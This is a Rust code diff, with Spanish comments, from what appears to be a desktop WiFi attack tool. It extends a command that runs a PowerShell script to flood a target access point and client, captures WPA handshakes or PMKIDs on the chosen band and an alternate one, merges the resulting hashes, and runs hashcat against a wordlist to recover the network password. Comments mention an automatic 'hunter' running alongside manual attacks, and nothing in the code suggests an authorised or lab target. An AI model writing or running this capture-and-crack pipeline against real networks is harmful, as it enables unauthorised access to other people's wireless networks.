@@ -17,6 +17,15 @@
 use serde::Serialize;
 use tauri::command;
 
+// Un solo rebind WinUSB a la vez. El cazador automático y un ataque manual
+// pueden pedir captura a la vez; dos rebinds simultáneos del mismo device
+// (medido 2026-12-04 11:26:56 + 11:27:15) se pisan: uno restaura el vendor
+// mientras el otro intenta abrir el chip y la captura "desaparece".
+fn aic_lock() -> &'static tauri::async_runtime::Mutex<()> {
+    static L: std::sync::OnceLock<tauri::async_runtime::Mutex<()>> = std::sync::OnceLock::new();
+    L.get_or_init(|| tauri::async_runtime::Mutex::new(()))
+}
+
 #[derive(Serialize)]
 pub struct UsbRawResult {
     pub success: bool,
@@ -395,6 +404,84 @@ pub async fn usb_raw_restore() -> UsbRawResult {
     }
 }
 
+/// Restaura el driver vendor `aicusbwifi/oem410.inf` del AIC8800D80 si una
+/// captura anterior lo dejo en WinUSB (la antena deja de ser WiFi para netsh).
+/// Ejecuta `aic_restore_vendor.ps1` y ESPERA su salida real: éxito = el script
+/// imprime `OK:` tras verificar el binding con Get-PnpDeviceProperty (regla 2,
+/// sin éxito simulado). Al arrancar la app ya elevada, el script corre inline
+/// sin volver a pedir UAC. Idempotente: si ya está en vendor, no hace nada.
+#[command]
+pub async fn aic_vendor_restore() -> UsbRawResult {
+    tauri::async_runtime::spawn_blocking(move || {
+        let dir = match usb_tx_dir() {
+            Some(d) => d,
+            None => {
+                return UsbRawResult {
+                    success: false,
+                    message: "❌ Binarios usb_tx no encontrados: no hay dónde buscar aic_restore_vendor.ps1".into(),
+                    output: String::new(),
+                }
+            }
+        };
+        let script = [
+            dir.join("aic_restore_vendor.ps1"),
+            dir.join("..").join("driver_re").join("usb_tx").join("aic_restore_vendor.ps1"),
+        ]
+        .into_iter()
+        .find(|p| p.exists());
+        let script = match script {
+            Some(p) => p,
+            None => {
+                return UsbRawResult {
+                    success: false,
+                    message: format!(
+                        "❌ aic_restore_vendor.ps1 no está en {} — restauración manual: \
+                         ejecuta ese script como administrador.",
+                        dir.display()
+                    ),
+                    output: String::new(),
+                }
+            }
+        };
+        let out = crate::process_util::hidden_command("powershell.exe")
+            .args([
+                "-NoProfile",
+                "-ExecutionPolicy",
+                "Bypass",
+                "-File",
+                &script.to_string_lossy(),
+            ])
+            .output();
+        match out {
+            Ok(o) => {
+                let stdout = String::from_utf8_lossy(&o.stdout).into_owned();
+                let stderr = String::from_utf8_lossy(&o.stderr).into_owned();
+                // Éxito REAL: el script verifico el binding y prints "OK:".
+                let ok = o.status.success() && stdout.contains("OK:");
+                UsbRawResult {
+                    success: ok,
+                    message: if ok {
+                        "AIC8800D80 restaurado a driver vendor (aicusbwifi): la antena vuelve a ser WiFi".into()
+                    } else {
+                        format!(
+                            "No se pudo restaurar vendor (exit {:?}): {}",
+                            o.status.code(),
+                            stdout.trim()
+                        )
+                    },
+                    output: format!(
+                        "{stdout}{}",
+                        if stderr.is_empty() { String::new() } else { format!("\n[stderr]\n{stderr}") }
+                    ),
+                }
+            }
+            Err(e) => UsbRawResult { success: false, message: format!("spawn: {e}"), output: String::new() },
+        }
+    })
+    .await
+    .unwrap_or_else(|_| UsbRawResult { success: false, message: "join error".into(), output: String::new() })
+}
+
 /// Prepara el RT3070 para TX raw (netr28ux → WinUSB) lanzando
 /// `winusb_prepare.ps1` auto-elevado (UAC). NO toca la alimentación ni hace
 /// kick FIRMWARE(8): solo cambia el binding de driver (reversible con
@@ -531,7 +618,7 @@ pub async fn usb_raw_scan(duration_secs: Option<u32>) -> UsbRawScanResult {
         }
         let ok = r.success && !networks.is_empty();
         let msg = if !r.success {
-            r.message.clone()
+            format!("usb-scan (RT3070 rt3070_scan.exe) {}; sin chip RT3070 usa Escanear/AIC8800D80 o proporciona .pcap/.22000", r.message.clone())
         } else if networks.is_empty() {
             // 0 beacons con chip vivo y radio inicializada = causa medida:
             // MCU muerto tras power-cycle (init_radio lo reporta y exige
@@ -780,6 +867,8 @@ pub async fn aic_handshake(
     scan_secs: Option<u64>,
     observe_secs: Option<u64>,
     wordlist: Option<String>,
+    alt_bssid: Option<String>,
+    alt_freq: Option<u16>,
 ) -> AicHandshakeResult {
     let fail = |msg: String| AicHandshakeResult {
         success: false, message: msg, pcap: String::new(), hash22000: String::new(),
@@ -808,19 +897,57 @@ pub async fn aic_handshake(
 
     let pcap = r"C:\Users\INdaHouse\AppData\Local\Temp\kilo\aic_handshake.pcap".to_string();
     let hash22000 = format!("{pcap}.22000");
+    // Banda alternativa del mismo SSID (cliente dual-band). Mismo UAC: el
+    // script solo la intenta si la banda elegida no capturo EAPOL.
+    let alt_pcap = r"C:\Users\INdaHouse\AppData\Local\Temp\kilo\aic_handshake_alt.pcap".to_string();
+    let alt_hash = format!("{alt_pcap}.22000");
+    let alt = alt_bssid.map(|s| s.trim().to_lowercase())
+        .filter(|s| is_mac(s) && s != &bssid)
+        .and_then(|s| alt_freq.filter(|f| *f >= 2400).map(|f| (s, f)));
     let log = "C:\\Users\\Public\\aic_handshake.log";
     let result_file = "C:\\Users\\Public\\aic_handshake.result";
+    let meta_file = "C:\\Users\\Public\\aic_handshake.meta";
+    let (pcap_m, hash_m) = (pcap.clone(), hash22000.clone());
+    // Serializa las capturas AIC: el cazador automático y el ataque manual
+    // pueden pedirla a la vez y dos rebinds WinUSB simultáneos se pisan (medido:
+    // uno restaura el vendor mientras el otro abre el chip -> "pcap no generado").
+    let _guard = aic_lock().lock().await;
     let _ = std::fs::remove_file(result_file);
     let _ = std::fs::remove_file(format!("{result_file}.out"));
+    let _ = std::fs::remove_file(format!("{result_file}.alt.out"));
+    let _ = std::fs::remove_file(&meta_file);
+
+    // Reutilizar una captura fresca del MISMO objetivo (mismo bssid+freq y <90 s)
+    // en vez de tirar lo ya capturado y volver a pedir WinUSB.
+    let meta = format!("bssid={bssid}\nfreq={freq}\n");
+    if let (Ok(b), Ok(t)) = (std::fs::read(&meta_file), std::fs::metadata(&pcap_m)) {
+        let s = String::from_utf8_lossy(&b);
+        let fresh = t.modified().ok()
+            .and_then(|m| m.elapsed().ok()).map(|d| d.as_secs() < 90).unwrap_or(false);
+        let has = std::fs::read(&pcap_m).map(|d| d.len() > 24).unwrap_or(false);
+        if s.contains(&format!("bssid={bssid}")) && s.contains(&format!("freq={freq}")) && fresh && has {
+            let out = std::fs::read_to_string(log).unwrap_or_default();
+            return finish(&pcap_m, &hash_m, ssid.as_str(), out, alt_pcap, alt_hash, root.clone(), wordlist.clone()).await;
+        }
+    }
+
     let _ = std::fs::remove_file(&pcap);
     let _ = std::fs::remove_file(&hash22000);
+    let _ = std::fs::remove_file(&alt_pcap);
+    let _ = std::fs::remove_file(&alt_hash);
+    let _ = std::fs::write(&meta_file, meta);
 
+    // SSID en hex para la vía clientless (auth+assoc -> M1/PMKID).
+    let ssid_hex: String = ssid.as_bytes().iter().map(|b| format!("{b:02x}")).collect();
     let q = |s: &str| s.replace('\'', "''");
+    let (alt_b, alt_f) = alt.clone().unwrap_or((String::new(), 0));
     let inner = format!(
         "& '{}' -Mode capture -Bssid '{}' -Freq {} -Client '{}' -Count {} -FloodSecs {} -TailSecs {} \
-         -Pcap '{}' -Exe '{}' -UsbInf '{}' -LogPath '{}' -ResultPath '{}'",
+         -Pcap '{}' -SsidHex '{}' -AltBssid '{}' -AltFreq {} -AltPcap '{}' \
+         -Exe '{}' -UsbInf '{}' -LogPath '{}' -ResultPath '{}'",
         q(&script), q(&bssid), freq, q(&client), count, scan_secs, observe_secs,
-        q(&pcap), q(&exe), q(&usb_inf), q(log), q(result_file),
+        q(&pcap), q(&ssid_hex), q(&alt_b), alt_f, q(&alt_pcap),
+        q(&exe), q(&usb_inf), q(log), q(result_file),
     );
     let spawn = tauri::async_runtime::spawn_blocking(move || {
         crate::process_util::hidden_command("powershell.exe")
@@ -828,16 +955,87 @@ pub async fn aic_handshake(
     }).await;
     let _ = match spawn { Ok(Ok(o)) => o, Ok(Err(e)) => return fail(format!("❌ No se pudo lanzar elevación (UAC): {e}")), Err(_) => return fail("join error".into()) };
     let log_text = std::fs::read_to_string(log).unwrap_or_default();
-    if !std::path::Path::new(&pcap).exists() {
-        return fail(format!("❌ No se generó pcap (¿UAC cancelado o sin cliente?). Log: {log}\n{log_text}"));
+    // Un pcap con SOLO la cabecera (24 bytes) no tiene ni un paquete: NO es una
+    // captura. `.exists()` no basta (medido: ap_frames=0, pcap=24B, result=0).
+    let pcap_len = std::fs::metadata(&pcap).map(|m| m.len()).unwrap_or(0);
+    if !std::path::Path::new(&pcap).exists() || pcap_len <= 24 {
+        let res = std::fs::read_to_string(result_file).unwrap_or_default();
+        let code = std::fs::read_to_string(format!("{result_file}.code")).unwrap_or_default();
+        let tail: Vec<String> = std::fs::read_to_string(format!("{result_file}.out")).unwrap_or_default()
+            .lines().rev().take(12).map(|s| s.to_string()).collect();
+        return fail(format!("❌ pcap vacío ({pcap_len} B, sin paquetes) (result='{}' code='{}'). Últimas líneas:\n{}\nLog: {log}\n{log_text}",
+            res.trim(), code.trim(), tail.into_iter().rev().collect::<Vec<_>>().join("\n")));
     }
+    finish(&pcap, &hash22000, ssid.as_str(), log_text, alt_pcap, alt_hash, root.clone(), wordlist.clone()).await
+}
 
+fn hlog_get(log: &str, key: &str) -> u32 {
+    let mut v = 0u32;
+    for tok in log.split(|c: char| c.is_whitespace()) {
+        if let Some(rest) = tok.strip_prefix(key) {
+            if let Some(n) = rest.strip_prefix('=').and_then(|s| s.parse::<u32>().ok()).or_else(|| rest.parse().ok()) {
+                v = n;
+            }
+        }
+    }
+    v
+}
+
+// Convierte el/los pcap a .22000, los fusiona y lanza hashcat. Devuelve un
+// veredicto honesto: hash crackeado, hash no crackeado, o EAPOL parcial.
+async fn finish(
+    pcap: &str,
+    hash22000: &str,
+    ssid: &str,
+    log_text: String,
+    alt_pcap: String,
+    alt_hash: String,
+    root: std::path::PathBuf,
+    wordlist: Option<String>,
+) -> AicHandshakeResult {
     let conv = crate::pcap_convert::convert_pcap_to_22000_with_ssid(
-        pcap.clone(), hash22000.clone(), Some(ssid.as_str())).await;
-    if conv.hash_count == 0 {
+        pcap.to_string(), hash22000.to_string(), Some(ssid)).await;
+
+    // Fusionar la banda alternativa si el script llego a intentarla.
+    let mut alt_msg = String::new();
+    let mut alt_partial = 0usize;
+    if std::path::Path::new(&alt_pcap).exists() {
+        let conv2 = crate::pcap_convert::convert_pcap_to_22000_with_ssid(
+            alt_pcap.clone(), alt_hash.clone(), Some(ssid)).await;
+        alt_partial = conv2.handshake_count;
+        let mut lines: Vec<String> = std::fs::read_to_string(&hash22000).unwrap_or_default()
+            .lines().filter(|l| !l.trim().is_empty()).map(|s| s.to_string()).collect();
+        for l in std::fs::read_to_string(&alt_hash).unwrap_or_default().lines() {
+            if !l.trim().is_empty() && !lines.iter().any(|x| x == l) { lines.push(l.to_string()); }
+        }
+        let _ = std::fs::write(&hash22000, lines.join("\n"));
+        alt_msg = format!(" Banda alternativa {}: {}.", alt_pcap, conv2.messages.join("; "));
+    }
+    let total = std::fs::read_to_string(&hash22000).unwrap_or_default()
+        .lines().filter(|l| !l.trim().is_empty()).count();
+
+    if total == 0 {
+        // Distinguir "no hay nada" de "hay EAPOL parcial": un EAPOL suelto
+        // (M1 o M3 sin pareja) no es crackeable y antes se reportaba como si
+        // el pcap estuviera vacio.
+        let partial_n = conv.handshake_count + alt_partial;
+        let partial = if partial_n > 0 {
+            // Contadores REALES del log de aic_fw (eapol/m1/m2/m3), no el numero
+            // de AP+STA con EAPOL que cuenta pcap_convert.
+            let m1 = hlog_get(&log_text, "m1="); let m2 = hlog_get(&log_text, "m2="); let m3 = hlog_get(&log_text, "m3=");
+            let eapol = hlog_get(&log_text, "eapol=");
+            let n = if eapol > 0 { eapol } else { partial_n as u32 };
+            if m1 > 0 && m2 == 0 {
+                format!("Se vieron {n} EAPOL (m1={m1}, m2={m2}, m3={m3}) pero sin M2 del cliente ni PMKID en M1: no es crackeable. La red no tiene clientes reales o no expone PMKID. ")
+            } else {
+                format!("Se vieron {n} EAPOL (m1={m1}, m2={m2}, m3={m3}) pero sin hash crackeable (no se pudo construir la pareja M1+M2). ")
+            }
+        } else {
+            String::new()
+        };
         return AicHandshakeResult { success: false,
-            message: format!("❌ pcap sin EAPOL/PMKID crackeable. {}", conv.messages.join("; ")),
-            pcap, hash22000, cracked: String::new(), output: log_text };
+            message: format!("❌ pcap sin hash crackeable. {partial}{}{alt_msg}", conv.messages.join("; ")),
+            pcap: pcap.to_string(), hash22000: hash22000.to_string(), cracked: String::new(), output: log_text };
     }
 
     let wl = wordlist.filter(|w| !w.trim().is_empty()).unwrap_or_else(|| {
@@ -851,7 +1049,7 @@ pub async fn aic_handshake(
     let crack_out = if !hc_ok || hc.is_empty() || !std::path::Path::new(&wl).exists() {
         format!("hashcat o wordlist no encontrados (hc='{hc}' wl='{wl}')")
     } else {
-        let hc2 = hc.clone(); let wl2 = wl.clone(); let h2 = hash22000.clone(); let c2 = cracked.clone();
+        let hc2 = hc.clone(); let wl2 = wl.clone(); let h2 = hash22000.to_string(); let c2 = cracked.clone();
         let out = tauri::async_runtime::spawn_blocking(move || {
             crate::process_util::hidden_command(&hc2)
                 .args(["-m","22000","-a","0",&h2,&wl2,"-o",&c2,"--potfile-disable","--force"])
@@ -865,9 +1063,9 @@ pub async fn aic_handshake(
     let message = if success {
         format!("✅ Handshake crackeado: {} (pcap={pcap}, hash={hash22000})", cracked_text.trim())
     } else {
-        format!("⚠️ EAPOL capturado y .22000 generado ({} hashes), pero no crackeado con la wordlist. {crack_out}", conv.hash_count)
+        format!("⚠️ EAPOL capturado y .22000 generado ({total} hashes), pero no crackeado con la wordlist. {crack_out}")
     };
-    AicHandshakeResult { success, message, pcap, hash22000, cracked, output: format!("{log_text}\n{crack_out}") }
+    AicHandshakeResult { success, message, pcap: pcap.to_string(), hash22000: hash22000.to_string(), cracked, output: format!("{log_text}\n{crack_out}") }
 }
 
 // ── E0-32b: escaneo read-only de clientes AIC8800D80 (sin TX) ────────────────
